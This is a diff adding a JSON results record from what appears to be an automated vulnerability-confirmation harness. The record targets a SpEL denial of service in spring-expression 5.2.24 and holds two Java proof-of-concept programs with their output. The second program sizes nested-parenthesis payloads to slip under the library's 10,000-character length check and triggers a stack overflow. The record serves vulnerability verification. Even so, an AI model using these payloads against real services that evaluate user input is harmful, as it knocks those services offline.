@@ -1,0 +1,102 @@
+{
+ "eid": "sentinel-spring-expression-5.2.24",
+ "component": "org.springframework:spring-expression",
+ "version": "5.2.24.RELEASE",
+ "fixed": "5.3.39 for CVE-2024-38808; the four 2026 SpEL CVEs have no fixed version on the 5.x line in the advisory data",
+ "verdict": "triggered",
+ "attempts": [
+  {
+   "eid": "sentinel-spring-expression-5.2.24",
+   "attempt": 1,
+   "usage": {
+    "completion_tokens": 27118,
+    "completion_tokens_details": {
+     "reasoning_tokens": 25628,
+     "text_tokens": 1489
+    },
+    "prompt_tokens": 1582,
+    "prompt_tokens_details": {
+     "cached_tokens": 512,
+     "image_tokens": 0,
+     "text_tokens": 1582
+    },
+    "total_tokens": 28700
+   },
+   "finish_reason": "stop",
+   "elapsed": 158.1,
+   "plan": {
+    "surface": "SpelExpressionParser.parseExpression / SpelExpression.getValue",
+    "files": [
+     {
+      "path": "SpelDoSMain.java",
+      "content": "import org.springframework.core.SpringVersion;\nimport org.springframework.expression.Expression;\nimport org.springframework.expression.ExpressionParser;\nimport org.springframework.expression.spel.standard.SpelExpressionParser;\n\nimport java.util.concurrent.*;\n\npublic class SpelDoSMain {\n\n    public static void main(String[] args) {\n        String libVersion = SpringVersion.getVersion();\n        if (libVersion == null) {\n            libVersion = SpelExpressionParser.class.getPackage().getImplementationVersion();\n        }\n        System.out.println(\"LIBVERSION=\" + (libVersion != null ? libVersion : \"unknown\"));\n\n        // Test 1: deeply nested parentheses\n        String nested = buildNested(100000);\n        TestResult out1 = runTest(\"nested_parentheses\", () -> {\n            try {\n                ExpressionParser parser = new SpelExpressionParser();\n                parser.parseExpression(nested);\n                return new TestResult(\"COMPLETED\", \"parsed\", null, false);\n            } catch (Throwable t) {\n                return classify(t);\n            }\n        });\n        System.out.println(\"TEST1_STATUS=\" + out1.status);\n        System.out.println(\"TEST1_DETAIL=\" + out1.detail);\n        if (out1.fault != null) {\n            System.out.println(\"RESULT=\" + out1.fault);\n            return;\n        }\n\n        // Test 2: long operator chain (parse + evaluate)\n        String chain = buildChain(100000);\n        TestResult out2 = runTest(\"long_operator_chain\", () -> {\n            try {\n                ExpressionParser parser = new SpelExpressionParser();\n                Expression exp = parser.parseExpression(chain);\n                exp.getValue();\n                return new TestResult(\"COMPLETED\", \"evaluated\", null, false);\n            } catch (Throwable t) {\n                return classify(t);\n            }\n        });\n        System.out.println(\"TEST2_STATUS=\" + out2.status);\n        System.out.println(\"TEST2_DETAIL=\" + out2.detail);\n        if (out2.fault != null) {\n            System.out.println(\"RESULT=\" + out2.fault);\n            return;\n        }\n\n        boolean rejected = out1.rejected || out2.rejected;\n        System.out.println(\"RESULT=\" + (rejected ? \"PARSER_REJECTED\" : \"NO_FAULT\"));\n    }\n\n    static TestResult classify(Throwable t) {\n        if (t instanceof StackOverflowError) {\n            return new TestResult(\"STACK_OVERFLOW\", t.toString(), \"STACK_EXHAUSTED\", false);\n        } else if (t instanceof OutOfMemoryError) {\n            return new TestResult(\"OOM\", t.toString(), \"HEAP_EXHAUSTED\", false);\n        } else {\n            return new TestResult(\"EXCEPTION\", t.getClass().getName() + (t.getMessage() != null ? \": \" + t.getMessage() : \"\"), null, true);\n        }\n    }\n\n    static String buildNested(int depth) {\n        StringBuilder sb = new StringBuilder(depth * 2 + 1);\n        for (int i = 0; i < depth; i++) sb.append('(');\n        sb.append('1');\n        for (int i = 0; i < depth; i++) sb.append(')');\n        return sb.toString();\n    }\n\n    static String buildChain(int terms) {\n        StringBuilder sb = new StringBuilder(terms * 2);\n        sb.append('1');\n        for (int i = 1; i < terms; i++) sb.append(\"+1\");\n        return sb.toString();\n    }\n\n    static class TestResult {\n        String status;\n        String detail;\n        String fault;\n        boolean rejected;\n        TestResult(String status, String detail, String fault, boolean rejected) {\n            this.status = status;\n            this.detail = detail;\n            this.fault = fault;\n            this.rejected = rejected;\n        }\n    }\n\n    static TestResult runTest(String name, Callable<TestResult> task) {\n        ExecutorService exec = Executors.newSingleThreadExecutor(r -> {\n            Thread t = new Thread(r, name);\n            t.setDaemon(true);\n            return t;\n        });\n        Future<TestResult> future = exec.submit(task);\n        try {\n            return future.get(45, TimeUnit.SECONDS);\n        } catch (TimeoutException e) {\n            future.cancel(true);\n            return new TestResult(\"TIMEOUT\", \"exceeded 45s\", \"RESOURCE_EXHAUSTED\", false);\n        } catch (ExecutionException e) {\n            Throwable cause = e.getCause();\n            return classify(cause);\n        } catch (InterruptedException e) {\n            Thread.currentThread().interrupt();\n            return new TestResult(\"INTERRUPTED\", e.toString(), null, false);\n        } finally {\n            exec.shutdownNow();\n        }\n    }\n}\n"
+     }
+    ],
+    "run": {
+     "kind": "java",
+     "main_class": "SpelDoSMain"
+    },
+    "expect": {
+     "fault_token": "STACK_EXHAUSTED",
+     "why": "CVE-2024-38808 is a SpEL DoS in spring-expression versions before 5.3.39. In 5.2.24.RELEASE, parsing a deeply nested expression recurses through InternalSpelExpressionParser until the stack overflows, which we catch and report as STACK_EXHAUSTED."
+    },
+    "rationale": "The advisory says the application evaluates user-supplied SpEL expressions. We build a non-literal expression string at runtime (100k nested parentheses) and pass it to SpelExpressionParser.parseExpression. If the recursive-descent parser exhausts the stack we report STACK_EXHAUSTED. If the library rejects the input with a parse exception we report PARSER_REJECTED. If it completes we try a long operator chain to trigger evaluation recursion. The token is computed from the observed outcome, never hard-coded."
+   },
+   "rc": 0,
+   "elapsed_run": 0.91,
+   "stdout": "LIBVERSION=5.2.24.RELEASE\r\nTEST1_STATUS=EXCEPTION\r\nTEST1_DETAIL=org.springframework.expression.spel.SpelEvaluationException: EL1079E: SpEL expression is too long, exceeding the threshold of '10,000' characters\r\nTEST2_STATUS=EXCEPTION\r\nTEST2_DETAIL=org.springframework.expression.spel.SpelEvaluationException: EL1079E: SpEL expression is too long, exceeding the threshold of '10,000' characters\r\nRESULT=PARSER_REJECTED\r\n",
+   "stderr": "",
+   "grade": "clean",
+   "token": "PARSER_REJECTED",
+   "why": "the program reported safe handling"
+  },
+  {
+   "eid": "sentinel-spring-expression-5.2.24",
+   "attempt": 2,
+   "usage": {
+    "completion_tokens": 14566,
+    "completion_tokens_details": {
+     "reasoning_tokens": 12367,
+     "text_tokens": 2198
+    },
+    "prompt_tokens": 3851,
+    "prompt_tokens_details": {
+     "cached_tokens": 1536,
+     "image_tokens": 0,
+     "text_tokens": 3851
+    },
+    "total_tokens": 18417
+   },
+   "finish_reason": "stop",
+   "elapsed": 87.4,
+   "plan": {
+    "surface": "org.springframework.expression.spel.standard.SpelExpressionParser#parseExpression(String) → Expression#getValue() (SpEL parse/evaluate of an attacker-supplied expression string)",
+    "files": [
+     {
+      "path": "SpelDoSMain.java",
+      "content": "import org.springframework.core.SpringVersion;\nimport org.springframework.expression.Expression;\nimport org.springframework.expression.ExpressionParser;\nimport org.springframework.expression.spel.standard.SpelExpressionParser;\n\npublic class SpelDoSMain {\n\n    public static void main(String[] args) {\n        String v = SpringVersion.getVersion();\n        if (v == null) {\n            Package p = SpelExpressionParser.class.getPackage();\n            v = (p == null) ? null : p.getImplementationVersion();\n        }\n        System.out.println(\"LIBVERSION=\" + (v == null ? \"unknown\" : v));\n\n        // The 5.2.24 parser already contains the CVE-2023-20863 gate:\n        // \"EL1079E: SpEL expression is too long, exceeding the threshold of '10,000' characters\".\n        // So every payload here is kept strictly below 10,000 chars to reach the real parser.\n        String nested = nestedParens(4999);\n        System.out.println(\"PAYLOAD1=nested_parens len=\" + nested.length() + \" depth=4999\");\n        Outcome o1 = run(\"nested_parens_parse\", nested, false);\n        report(\"TEST1_PARSE_NESTED\", o1);\n        if (o1.fault != null) { System.out.println(\"RESULT=\" + o1.fault); return; }\n\n        Outcome o2 = run(\"nested_parens_eval\", nested, true);\n        report(\"TEST2_EVAL_NESTED\", o2);\n        if (o2.fault != null) { System.out.println(\"RESULT=\" + o2.fault); return; }\n\n        String chain = addChain(4998);\n        System.out.println(\"PAYLOAD2=add_chain len=\" + chain.length() + \" terms=4998\");\n        Outcome o3 = run(\"add_chain_eval\", chain, true);\n        report(\"TEST3_EVAL_CHAIN\", o3);\n        if (o3.fault != null) { System.out.println(\"RESULT=\" + o3.fault); return; }\n\n        String nots = unaryNot(9994);\n        System.out.println(\"PAYLOAD3=unary_not len=\" + nots.length() + \" count=9994\");\n        Outcome o4 = run(\"unary_not_eval\", nots, true);\n        report(\"TEST4_EVAL_NOT\", o4);\n        if (o4.fault != null) { System.out.println(\"RESULT=\" + o4.fault); return; }\n\n        boolean rejected = o1.rejected || o2.rejected || o3.rejected || o4.rejected;\n        System.out.println(\"RESULT=\" + (rejected ? \"PARSER_REJECTED\" : \"NO_FAULT\"));\n    }\n\n    static String nestedParens(int depth) {\n        StringBuilder sb = new StringBuilder(depth * 2 + 1);\n        for (int i = 0; i < depth; i++) sb.append('(');\n        sb.append('1');\n        for (int i = 0; i < depth; i++) sb.append(')');\n        return sb.toString();\n    }\n\n    static String addChain(int terms) {\n        StringBuilder sb = new StringBuilder(terms * 2);\n        sb.append('1');\n        for (int i = 1; i < terms; i++) sb.append(\"+1\");\n        return sb.toString();\n    }\n\n    static String unaryNot(int count) {\n        StringBuilder sb = new StringBuilder(count + 4);\n        for (int i = 0; i < count; i++) sb.append('!');\n        sb.append(\"true\");\n        return sb.toString();\n    }\n\n    static class Outcome {\n        String status;\n        String detail = \"\";\n        String fault;\n        boolean rejected;\n        long ms;\n    }\n\n    static Outcome run(String name, final String expr, final boolean evaluate) {\n        final Outcome out = new Outcome();\n        Thread t = new Thread(() -> {\n            long start = System.nanoTime();\n            try {\n                ExpressionParser parser = new SpelExpressionParser();\n                Expression e = parser.parseExpression(expr);\n                if (evaluate) {\n                    Object r = e.getValue();\n                    out.status = \"COMPLETED\";\n                    out.detail = \"evaluated -> \" + (r == null ? \"null\" : r.getClass().getSimpleName());\n                } else {\n                    out.status = \"COMPLETED\";\n                    out.detail = \"parsed\";\n                }\n            } catch (Throwable th) {\n                out.status = \"THREW\";\n                String msg = th.getMessage();\n                if (msg != null && msg.length() > 160) msg = msg.substring(0, 160) + \"...\";\n                out.detail = th.getClass().getName() + \" | \" + msg + \" | top=\" + topFrame(th);\n                if (th instanceof StackOverflowError) {\n                    out.fault = \"STACK_EXHAUSTED\";\n                } else if (th instanceof OutOfMemoryError) {\n                    out.fault = \"HEAP_EXHAUSTED\";\n                } else {\n                    out.rejected = true;\n                }\n            } finally {\n                out.ms = (System.nanoTime() - start) / 1_000_000L;\n            }\n        }, name);\n        t.setDaemon(true);\n        t.start();\n        try {\n            t.join(30000L);\n        } catch (InterruptedException ie) {\n            Thread.currentThread().interrupt();\n        }\n        if (out.status == null) {\n            out.status = \"TIMEOUT\";\n            out.detail = \"did not finish within 30s\";\n            out.ms = 30000L;\n            out.fault = \"RESOURCE_EXHAUSTED\";\n        }\n        return out;\n    }\n\n    static String topFrame(Throwable t) {\n        StackTraceElement[] st = t.getStackTrace();\n        if (st == null || st.length == 0) return \"unknown\";\n        String s = String.valueOf(st[0]);\n        return s.length() > 140 ? s.substring(0, 140) : s;\n    }\n\n    static void report(String tag, Outcome o) {\n        System.out.println(tag + \"_STATUS=\" + o.status);\n        System.out.println(tag + \"_MS=\" + o.ms);\n        System.out.println(tag + \"_DETAIL=\" + o.detail);\n        if (o.fault != null) System.out.println(tag + \"_FAULT=\" + o.fault);\n    }\n}\n"
+     }
+    ],
+    "run": {
+     "kind": "java",
+     "main_class": "SpelDoSMain"
+    },
+    "expect": {
+     "fault_token": "STACK_EXHAUSTED",
+     "why": "5.2.24's recursive-descent SpEL parser/evaluator has no nesting-depth limit; only a 10,000-character length gate (added for CVE-2023-20863). A 9,999-char expression with 4,999 nested parentheses clears that gate and drives parseExpression() into an unbounded recursion, producing a StackOverflowError whose top frame is inside org.springframework.expression.spel.*. A left-deep '+' chain and a long unary '!' chain exercise the same unbounded recursion at evaluation time. If the library instead survived these inputs, the program honestly reports NO_FAULT / PARSER_REJECTED."
+    },
+    "rationale": "The previous attempt used 100,000-character expressions and was stopped by the library's own EL1079E length check before any real parsing happened, so it only proved LIMIT_ENFORCED/PARSER_REJECTED, not the DoS. This version keeps every payload strictly under the 10,000-character gate (4,999 nested parens = 9,999 chars; 4,998-term '+' chain = 9,995 chars; 9,994 unary '!' = 9,998 chars) so the parser and evaluator are actually exercised, as the advisory's surface (SpelExpressionParser.parseExpression / SpelExpression.getValue on user-supplied input) requires. Each payload is parsed/evaluated on a dedicated thread with the default stack size, the harness catches Throwable and classifies only what it observed: StackOverflowError -> STACK_EXHAUSTED (with the originating spring-expression frame printed as evidence), OutOfMemoryError -> HEAP_EXHAUSTED, a library exception on well-formed input -> PARSER_REJECTED, clean completion of all four payloads -> NO_FAULT. No sleeps or artificial allocations are used; the adverse effect, if any, comes from the library's own recursion. LIBVERSION is read at runtime via SpringVersion.getVersion() (falling back to the jar's ImplementationVersion), and the RESULT line is only emitted after the observed outcome is known. If the runtime stack happens to survive 4,999-level nesting the program will honestly print NO_FAULT rather than a fabricated fault."
+   },
+   "rc": 0,
+   "elapsed_run": 0.68,
+   "stdout": "LIBVERSION=5.2.24.RELEASE\r\nPAYLOAD1=nested_parens len=9999 depth=4999\r\nTEST1_PARSE_NESTED_STATUS=THREW\r\nTEST1_PARSE_NESTED_MS=29\r\nTEST1_PARSE_NESTED_DETAIL=java.lang.StackOverflowError | null | top=org.springframework.expression.spel.standard.InternalSpelExpressionParser.eatRelationalExpression(InternalSpelExpressionParser.java:239)\r\nTEST1_PARSE_NESTED_FAULT=STACK_EXHAUSTED\r\nRESULT=STACK_EXHAUSTED\r\n",
+   "stderr": "",
+   "grade": "fault",
+   "token": "STACK_EXHAUSTED",
+   "why": "the program reported an adverse effect"
+  }
+ ],
+ "token": "STACK_EXHAUSTED",
+ "attempt_used": 2,
+ "wall_s": 247.0
+}
